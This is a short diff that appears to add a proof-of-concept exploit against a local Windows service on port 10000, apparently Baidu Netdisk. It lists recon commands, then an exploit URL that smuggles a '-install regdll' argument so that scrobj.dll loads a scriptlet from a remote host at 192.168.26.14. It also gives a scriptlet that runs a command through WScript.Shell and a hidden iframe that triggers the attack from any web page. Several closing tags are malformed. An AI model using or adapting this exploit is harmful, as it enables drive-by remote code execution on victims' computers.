@@ -1,0 +1,19 @@
+netstat -ano|findstr 10000 （是否开启端口）
+tasklist /svc |findstr xxx （监听端口程序）
+https://127.0.0.1:10000/?method=GetVersion （查看版本）
+
+
+
+https://127.0.0.1:10000/?method=OpenSafeBox&uk=n0o0b -install regdll "C:\Windows\System32\scrobj.dll\" /u /i:http://192.168.26.14:8000/poc.xml "..\..\..\..\..\..\..\..\Users\Administrator\AppData\Roaming\baidu\BaiduNetdisk"
+
+
+
+
+<?xml version="1.0"?><scriptlet><registration progid="poc" classid="{10001111-0000-0000-0000-0000FEEDACDC}"> <script language="JScript">   <![CDATA[    var r = new ActiveXObject("WScript.Shell").Run("cmd.exe /c calc.exe");   ]]> </script></registration></scriptle>
+
+
+
+
+<html><iframewidth="1px"height="1px"referrerpolicy="no-referrer"src='https://127.0.0.1:10000/?method=OpenSafeBox&uk=a%20-install%20regdll%20%22C:\\windows\\system32\\scrobj.dll\%22%20/u%20/i:http://192.168.26.14:8000/poc.xml%20\%22\\..\\..\\..\\..\\..\\..\\..\\Users\Administrator\AppData\Roaming\baidu\BaiduNetdisk'></ifram></html>
+
+
